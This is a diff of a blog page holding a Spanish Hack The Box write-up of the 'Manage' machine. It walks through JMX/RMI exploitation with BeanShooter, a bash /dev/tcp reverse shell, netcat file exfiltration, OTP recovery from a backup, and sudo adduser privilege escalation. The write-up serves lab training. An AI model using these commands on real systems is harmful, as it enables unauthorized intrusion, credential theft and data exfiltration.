@@ -1,15 +1,297 @@
 <!doctype html>
-<html lang="es">
+<html lang="es" data-tema="oscuro">
 <head>
-<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta charset="utf-8"><base href="/"><script>history.replaceState(null, "", '/' + location.search + '#/post/manage'); document.querySelector("base").remove()</script><meta name="viewport" content="width=device-width,initial-scale=1">
 <title>Manage — HTB Writeup | b4rp</title>
 <meta name="description" content="Un endpoint JMX expuesto por Java RMI filtra credenciales y permite ejecución de comandos con BeanShooter. Unos códigos OTP recuperados de un backup y un sudoers mal configurado con adduser llevan a root.">
-<meta property="og:type" content="article"><meta property="og:site_name" content="b4rp"><meta property="og:title" content="Manage — HTB Writeup | b4rp"><meta property="og:description" content="Un endpoint JMX expuesto por Java RMI filtra credenciales y permite ejecución de comandos con BeanShooter. Unos códigos OTP recuperados de un backup y un sudoers mal configurado con adduser llevan a root.">
+<meta property="og:type" content="article"><meta property="og:site_name" content="b4rp"><meta property="og:title" content="Manage — HTB Writeup"><meta property="og:description" content="Un endpoint JMX expuesto por Java RMI filtra credenciales y permite ejecución de comandos con BeanShooter. Unos códigos OTP recuperados de un backup y un sudoers mal configurado con adduser llevan a root.">
 <meta property="og:url" content="https://b4rp.github.io/posts/manage/"><meta property="og:image" content="https://b4rp.github.io/contenido/img/manage/9f776202-c45c-4eed-aa55-a261c0cbd386.png"><meta name="twitter:card" content="summary_large_image">
-<link rel="icon" type="image/svg+xml" href="/icono.svg">
-<script>location.replace('/' + location.search + '#/post/manage')</script>
-<meta http-equiv="refresh" content="1;url=/#/post/manage">
-<style>body{margin:0;padding:40px;background:#0b0b0d;color:#ededee;font:16px monospace}a{color:#ff4d50}</style>
+<link rel="canonical" href="https://b4rp.github.io/posts/manage/">
+<link rel="alternate" hreflang="es" href="https://b4rp.github.io/posts/manage/"><link rel="alternate" hreflang="en" href="https://b4rp.github.io/en/posts/manage/"><link rel="alternate" hreflang="x-default" href="https://b4rp.github.io/posts/manage/">
+<script type="application/ld+json">{"@context": "https://schema.org", "@type": "BlogPosting", "headline": "Manage — HTB Writeup", "description": "Un endpoint JMX expuesto por Java RMI filtra credenciales y permite ejecución de comandos con BeanShooter. Unos códigos OTP recuperados de un backup y un sudoers mal configurado con adduser llevan a root.", "inLanguage": "es", "datePublished": "2026-11-04T23:00:00-03:00", "image": "https://b4rp.github.io/contenido/img/manage/9f776202-c45c-4eed-aa55-a261c0cbd386.png", "url": "https://b4rp.github.io/posts/manage/", "keywords": ["linux", "tomcat", "java-rmi", "jmx", "privilege-escalation"], "author": {"@type": "Person", "name": "b4rp", "url": "https://b4rp.github.io/"}}</script>
+<link rel="alternate" type="application/atom+xml" title="b4rp" href="feed.xml">
+<link rel="icon" href="favicon.ico" sizes="32x32">
+<link rel="icon" type="image/svg+xml" href="icono.svg">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Mono:wght@400;700&family=Space+Grotesk:wght@700&display=swap" media="print" onload="this.media='all'">
+<link rel="stylesheet" href="estilo.css?v=90">
+<link rel="stylesheet" href="extras.css?v=90">
 </head>
-<body><p>Esta página se movió: <a href="/#/post/manage">Manage — HTB Writeup | b4rp</a></p></body>
+<body>
+<canvas id="fondo" aria-hidden="true"></canvas>
+<div id="progreso" aria-hidden="true"></div>
+<header class="barra-sup"><div>
+  <a class="logo" href="#/"><i class="logo-ico" aria-hidden="true"><svg viewBox="0 0 48 48" width="38" height="38"><path fill="#2b2b31" stroke="var(--texto)" stroke-width="1.8" stroke-linejoin="round" d="M24 2C11.5 2 5.5 12.5 5.5 25c0 5 .5 8-2.5 13.5C8.5 44 15 46 24 46s15.5-2 21-7.5C42 33 42.5 30 42.5 25 42.5 12.5 36.5 2 24 2Z"/><path fill="#0b0b0d" d="M24 5.5C14 5.5 9 13.5 9 23.5c0 9 5.5 20 15 20s15-11 15-20c0-10-5-18-15-18Z"/><path fill="#e31e24" d="M24 7.5C15.5 7.5 11 14 11 22.5c0 5.5 1.4 9.8 4.3 13.2 2.6 3 5 5.8 8.7 5.8s6.1-2.8 8.7-5.8C35.6 32.3 37 28 37 22.5 37 14 32.5 7.5 24 7.5Z"/><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/><g transform="translate(48 0) scale(-1 1)"><path fill="#120203" d="M23.3 29.2C21 24.6 15.7 23.4 11.7 17c-1.7 5.8-.9 13 3.8 17.2 3.3-.6 6.4-2.2 7.8-5Z"/><path class="mirada" fill="#fff" d="M20.7 28.6c-1.7-2.7-5.2-3.9-7.3-7-.8 2.7-.3 7.6 2.7 10 1.9.2 4.3-.9 4.6-3Z"/></g></svg></i>b4rp</a>
+  <button id="menu" type="button" data-ia="menu" aria-label="Menú" aria-expanded="false"><i data-icono="menu"></i></button>
+  <nav id="nav"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a></nav>
+  <button id="buscador" type="button" data-ia="buscar todo" aria-label="Buscar en todo el sitio" aria-haspopup="dialog"><i data-icono="lupa"></i><kbd>Ctrl K</kbd></button>
+  <button id="idioma" type="button" data-ia="idioma" aria-label="Cambiar idioma"><b data-l="es">ES</b><b data-l="en">EN</b></button>
+  <button id="tema" type="button" role="switch" data-ia="tema" aria-label="Cambiar tema" aria-checked="true"></button>
+</div></header>
+
+<div id="vista"><main class="pagina lectura"><div class="texto"><h1>Manage — HTB Writeup</h1><p class="entrada">Un endpoint JMX expuesto por Java RMI filtra credenciales y permite ejecución de comandos con BeanShooter. Unos códigos OTP recuperados de un backup y un sudoers mal configurado con adduser llevan a root.</p><div class="cuerpo"><h2 id="s-enumeración">Enumeración</h2>
+
+<h3 id="s-nmap">Nmap</h3>
+
+<p>Comienzo con un escaneo de Nmap y encuentro tres puertos abiertos: OpenSSH en el puerto 22, un servidor web Apache Tomcat en el puerto 8080 y un servicio Java RMI en el puerto 2222.</p>
+
+<pre><code>22/tcp   open  ssh      OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 a9:36:3d:1d:43:62:bd:b3:88:5e:37:b1:fa:bb:87:64 (ECDSA)
+|_  256 da:3b:11:08:81:43:2f:4c:25:42:ae:9b:7f:8c:57:98 (ED25519)
+2222/tcp open  java-rmi Java RMI
+| rmi-dumpregistry:
+|   jmxrmi
+|     javax.management.remote.rmi.RMIServerImpl_Stub
+|     @127.0.1.1:41163
+|     extends
+|       java.rmi.server.RemoteStub
+|       extends
+|_        java.rmi.server.RemoteObject
+8080/tcp open  http     Apache Tomcat 10.1.19
+|_http-favicon: Apache Tomcat
+|_http-title: Apache Tomcat/10.1.19
+</code></pre>
+
+<div class="tabla"><table>
+  <thead>
+    <tr>
+      <th>Puerto</th>
+      <th>Servicio</th>
+      <th>Versión</th>
+    </tr>
+  </thead>
+  <tbody>
+    <tr>
+      <td>22</td>
+      <td>SSH</td>
+      <td>OpenSSH 8.9p1 Ubuntu</td>
+    </tr>
+    <tr>
+      <td>2222</td>
+      <td>Java RMI</td>
+      <td>jmxrmi</td>
+    </tr>
+    <tr>
+      <td>8080</td>
+      <td>HTTP</td>
+      <td>Apache Tomcat 10.1.19</td>
+    </tr>
+  </tbody>
+</table></div>
+
+<h3 id="s-puerto-8080-apache-tomcat">Puerto 8080: Apache Tomcat</h3>
+
+<p>De acuerdo con la salida de Nmap, en el puerto 8080 corre un servicio HTTP. Al acceder desde el navegador solo se muestra la página por defecto de Apache Tomcat.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-01.webp" width="617" height="546" alt="Pantalla por defecto de Apache Tomcat" /></p>
+
+<p>Tras una revisión superficial no encuentro nada explotable en este servicio, por lo que centro el análisis en el servicio Java RMI del puerto 2222.</p>
+
+<h3 id="s-puerto-2222-java-rmi--jmx">Puerto 2222: Java RMI / JMX</h3>
+
+<p>Una enumeración más profunda con Nmap sobre este puerto arroja el siguiente resultado:</p>
+
+<pre><code>2222/tcp open  java-rmi Java RMI
+| rmi-dumpregistry:
+|   jmxrmi
+|     javax.management.remote.rmi.RMIServerImpl_Stub
+|     @127.0.1.1:41163
+</code></pre>
+
+<p>Este puerto expone un servicio Java RMI (Remote Method Invocation), un mecanismo que permite a objetos Java invocar métodos de manera remota sobre la red. Una configuración deficiente de este servicio puede derivar en ejecución remota de código.</p>
+
+<p>En el registro RMI aparece expuesto el objeto <code>jmxrmi</code>, lo que indica la presencia de un endpoint JMX accesible.</p>
+
+<ul>
+  <li><strong>JMX (Java Management Extensions):</strong> API de Java orientada a la gestión y supervisión de aplicaciones y recursos. Permite acceder a objetos administrados conocidos como <strong>MBeans</strong> (Managed Beans), los cuales exponen atributos y operaciones para su administración remota o local. Es ampliamente utilizado para monitorización, configuración y gestión de aplicaciones Java en producción.</li>
+</ul>
+
+<p>Para enumerar el endpoint utilizo <strong>BeanShooter</strong>, una herramienta diseñada específicamente para la enumeración y explotación de servicios JMX. Puede obtenerse clonando el repositorio desde GitHub y compilando con Maven, o descargando directamente el binario precompilado de la última release.</p>
+
+<p>Con la versión <strong>beanshooter-4.1.0-jar-with-dependencies.jar</strong> ejecuto un escaneo de enumeración contra el objetivo:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>java <span class="nt">-jar</span> beanshooter-4.1.0-jar-with-dependencies.jar enum 10.129.234.57 2222
+</code></pre></div></div>
+
+<p>El resultado confirma que el endpoint JMX es <strong>vulnerable</strong> y, al finalizar el escaneo, la herramienta revela dos credenciales: una para el usuario <code>manager</code> y otra para <code>admin</code>.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-02.webp" width="721" height="276" alt="Enumeración JMX con BeanShooter" /></p>
+
+<h2 id="s-explotación">Explotación</h2>
+
+<p>Una de las funcionalidades más útiles de BeanShooter es la posibilidad de desplegar un MBean malicioso para obtener una shell interactiva. El proceso requiere dos pasos.</p>
+
+<p>Primero, despliego el MBean <code>tonka</code> en modo estándar:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>java <span class="nt">-jar</span> beanshooter-4.1.0-jar-with-dependencies.jar standard 10.129.234.57 2222 tonka
+</code></pre></div></div>
+
+<p>Luego, invoco el método de ejecución de comandos del MBean para obtener una shell:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>java <span class="nt">-jar</span> beanshooter-4.1.0-jar-with-dependencies.jar tonka shell 10.129.234.57 2222
+</code></pre></div></div>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-03.webp" width="1074" height="283" alt="Shell obtenida mediante BeanShooter" /></p>
+
+<p>Obtengo ejecución de comandos como el usuario de servicio <strong>tomcat</strong>. Localizo la flag de usuario en <code>/opt/tomcat/user.txt</code>.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-04.webp" width="1035" height="100" alt="Flag de usuario" /></p>
+
+<h2 id="s-movimiento-lateral">Movimiento lateral</h2>
+
+<p>Con acceso como <code>tomcat</code>, reviso los privilegios disponibles y enumero los usuarios locales del sistema.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-05.webp" width="417" height="73" alt="Enumeración de usuarios locales" /></p>
+
+<p>Dado que la shell obtenida mediante BeanShooter es inestable, establezco una reverse shell más estable desde la máquina objetivo:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>bash <span class="nt">-c</span> <span class="s1">'bash -i &gt;&amp; /dev/tcp/10.10.15.15/7777 0&gt;&amp;1'</span>
+</code></pre></div></div>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-06.webp" width="649" height="129" alt="Reverse shell estable" /></p>
+
+<p>Tras recibir la conexión, estabilizo la TTY y pruebo a reutilizar las credenciales obtenidas en la fase de enumeración. Estas corresponden al usuario <strong>useradmin</strong>, cuya cuenta tiene habilitada autenticación de dos factores (OTP), por lo que el acceso queda bloqueado sin el código correspondiente.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-07.webp" width="253" height="79" alt="Acceso bloqueado por OTP" /></p>
+
+<p>Al revisar los archivos propios de <code>useradmin</code>, identifico uno de interés y lo transfiero a mi máquina de ataque.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-08.webp" width="519" height="120" alt="Archivo de interés en useradmin" /></p>
+
+<p>Para la transferencia, pongo mi máquina en escucha:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc <span class="nt">-lvp</span> 1234 <span class="o">&gt;</span> backup.tar.gz
+</code></pre></div></div>
+
+<p>Y desde la víctima envío el archivo:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nc 10.10.15.15 1234 &lt; backup.tar.gz
+</code></pre></div></div>
+
+<p>Una vez recibido, extraigo el contenido del archivo con <code>tar</code>:</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">tar</span> <span class="nt">-xvzf</span> backup.tar.gz
+</code></pre></div></div>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-09.webp" width="531" height="267" alt="Archivos extraídos del backup" /></p>
+
+<p>Entre los archivos extraídos encuentro datos de configuración de <code>useradmin</code>. Al intentar autenticarme con la clave SSH, el sistema sigue solicitando el código OTP, por lo que reviso el archivo <code>.google_authenticator</code>, que contiene la semilla y los códigos de recuperación del segundo factor.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-10.webp" width="571" height="402" alt="Archivo google_authenticator" /></p>
+
+<p>Con los códigos OTP recuperados, logro autenticarme exitosamente como <code>useradmin</code>.</p>
+
+<h2 id="s-escalada-de-privilegios">Escalada de privilegios</h2>
+
+<p>Ya como <code>useradmin</code>, realizo una enumeración básica de privilegios.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-11.webp" width="756" height="183" alt="Enumeración de privilegios como useradmin" /></p>
+
+<p>La salida de <code>sudo -l</code> muestra que el usuario tiene permiso para ejecutar <code>adduser</code> como root sin contraseña, con el nombre de usuario restringido a caracteres alfanuméricos. Tras probar distintos vectores (crear una cuenta de sistema con <code>sudo /usr/sbin/adduser test --system</code>, inyectar caracteres de escape, entre otros) sin éxito, el análisis se centra en el archivo <strong>sudoers</strong>, ubicado en <code>/etc/sudoers</code>. Como no tengo permisos de lectura sobre él, reviso la configuración estándar que trae Ubuntu por defecto:</p>
+
+<pre><code>#
+# This file MUST be edited with the 'visudo' command as root.
+#
+# Please consider adding local content in /etc/sudoers.d/ instead of
+# directly modifying this file.
+#
+# See the man page for details on how to write a sudoers file.
+#
+Defaults        env_reset
+Defaults        mail_badpass
+Defaults        secure_path="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/snap/bin"
+Defaults        use_pty
+
+# This preserves proxy settings from user environments of root
+# equivalent users (group sudo)
+#Defaults:%sudo env_keep += "http_proxy https_proxy ftp_proxy all_proxy no_proxy"
+
+# This allows running arbitrary commands, but so does ALL, and it means
+# different sudoers have their choice of editor respected.
+#Defaults:%sudo env_keep += "EDITOR"
+
+# Completely harmless preservation of a user preference.
+#Defaults:%sudo env_keep += "GREP_COLOR"
+
+# While you shouldn't normally run git as root, you need to with etckeeper
+#Defaults:%sudo env_keep += "GIT_AUTHOR_* GIT_COMMITTER_*"
+
+# Per-user preferences; root won't have sensible values for them.
+#Defaults:%sudo env_keep += "EMAIL DEBEMAIL DEBFULLNAME"
+
+# "sudo scp" or "sudo rsync" should be able to use your SSH agent.
+#Defaults:%sudo env_keep += "SSH_AGENT_PID SSH_AUTH_SOCK"
+
+# Ditto for GPG agent
+#Defaults:%sudo env_keep += "GPG_AGENT_INFO"
+
+# Host alias specification
+
+# User alias specification
+
+# Cmnd alias specification
+
+# User privilege specification
+root    ALL=(ALL:ALL) ALL
+
+# Members of the admin group may gain root privileges
+%admin ALL=(ALL) ALL
+
+# Allow members of group sudo to execute any command
+%sudo   ALL=(ALL:ALL) ALL
+
+# See sudoers(5) for more information on "@include" directives:
+
+@includedir /etc/sudoers.d
+</code></pre>
+
+<p>La línea clave es <code>%admin ALL=(ALL) ALL</code>, que otorga privilegios <code>sudo</code> completos a cualquier miembro del grupo <code>admin</code>. Es una regla heredada de versiones antiguas de Ubuntu: la línea sigue en el archivo, pero el grupo ya no viene creado por defecto. Además, <code>adduser</code> crea para cada usuario nuevo un grupo con su mismo nombre, así que un usuario llamado exactamente <code>admin</code> queda dentro del grupo <code>admin</code>.</p>
+
+<p>Verifico en <code>/etc/passwd</code> que ese usuario no existe todavía en el sistema, lo que confirma que el vector es viable. Aprovechando el permiso de <code>sudo</code> sobre <code>adduser</code>, creo un usuario llamado <code>admin</code> y le asigno una contraseña:</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-12.webp" width="445" height="316" alt="Creación de usuario admin" /></p>
+
+<p>Como se observa en la salida, el nuevo usuario queda efectivamente asociado al grupo <code>admin</code>. A continuación, cambio a esa cuenta y confirmo que dispone de privilegios <code>sudo</code> completos.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-13.webp" width="576" height="126" alt="Privilegios sudo completos" /></p>
+
+<p>Desde esta cuenta puedo ejecutar cualquier comando como root mediante <code>sudo</code>, o escalar directamente a una shell de root.</p>
+
+<p>Con esto se completa el compromiso total de la máquina. La flag de root se encuentra en <code>/root/root.txt</code>.</p>
+
+<p><img loading="lazy" src="contenido/img/manage/manage-14.webp" width="336" height="73" alt="Flag de root" /></p>
+</div></div></main></div>
+<footer>
+  <p class="frase"><span>hack</span>, <span>learn</span>, <span>write it down</span>, <span>repeat</span></p>
+  <p class="pie"><a href="#/blog" data-i="nav.blog">Writeups</a><a href="#/proyectos" data-i="nav.proyectos">Proyectos</a><a href="#/about" data-i="nav.about">About</a><button type="button" data-abre="juego" data-i="j.titulo">Caza de bugs</button><button type="button" data-abre="atajos" data-i="atajos">Atajos</button><a href="https://github.com/b4rp">GitHub</a><a href="feed.xml">RSS</a></p>
+  <p>© b4rp</p>
+</footer>
+<button id="subir" type="button" data-ia="subir" aria-label="Subir" hidden><i data-icono="subir"></i></button>
+<canvas id="transicion" aria-hidden="true"></canvas>
+<canvas id="capa" aria-hidden="true" hidden></canvas>
+
+<script src="datos.js?v=90"></script>
+<script src="contenido/manage.js"></script>
+<script src="iconos.js?v=90"></script>
+<script src="idioma.js?v=90"></script>
+<script src="letras.js?v=90"></script>
+<script src="arana.js?v=90"></script>
+<script src="tema.js?v=90"></script>
+<script src="zeus-dibujo.js?v=90"></script>
+<script src="trazos.js?v=90"></script>
+<script src="formas.js?v=90"></script>
+<script src="figuras.js?v=90"></script>
+<script src="hilo.js?v=90"></script>
+<script src="paginas.js?v=90"></script>
+<script src="extras.js?v=90"></script>
+<script src="lectura.js?v=90"></script>
+<script src="taller.js?v=90"></script>
+<script src="juego.js?v=90"></script>
+<script src="app.js?v=90"></script>
+<script src="mano.js?v=90"></script>
+<script src="mascota.js?v=90"></script>
+<script src="fondo.js?v=90"></script>
+
+</body>
 </html>
